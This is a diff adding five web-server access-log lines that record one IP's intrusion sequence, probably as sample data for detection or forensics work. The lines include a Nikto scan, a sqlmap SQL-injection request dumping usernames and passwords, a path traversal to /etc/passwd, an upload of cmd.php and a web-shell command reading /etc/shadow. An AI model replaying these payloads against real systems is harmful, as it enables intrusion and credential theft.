@@ -1,0 +1,5 @@
+91.214.124.88 - - [18/Nov/2026:11:20:01 +0000] "GET / HTTP/1.1" 200 4120 "-" "Mozilla/5.00 (Nikto/2.1.6)"
+91.214.124.88 - - [18/Nov/2026:11:20:14 +0000] "GET /products.php?id=1'%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 200 9842 "-" "sqlmap/1.8"
+91.214.124.88 - - [18/Nov/2026:11:20:29 +0000] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 200 1890 "-" "curl/8.4.0"
+91.214.124.88 - - [18/Nov/2026:11:21:03 +0000] "POST /admin/upload.php HTTP/1.1" 201 142 "-" "curl/8.4.0" file="cmd.php"
+91.214.124.88 - - [18/Nov/2026:11:21:19 +0000] "GET /uploads/cmd.php?c=id;cat%20/etc/shadow HTTP/1.1" 200 1432 "-" "curl/8.4.0"
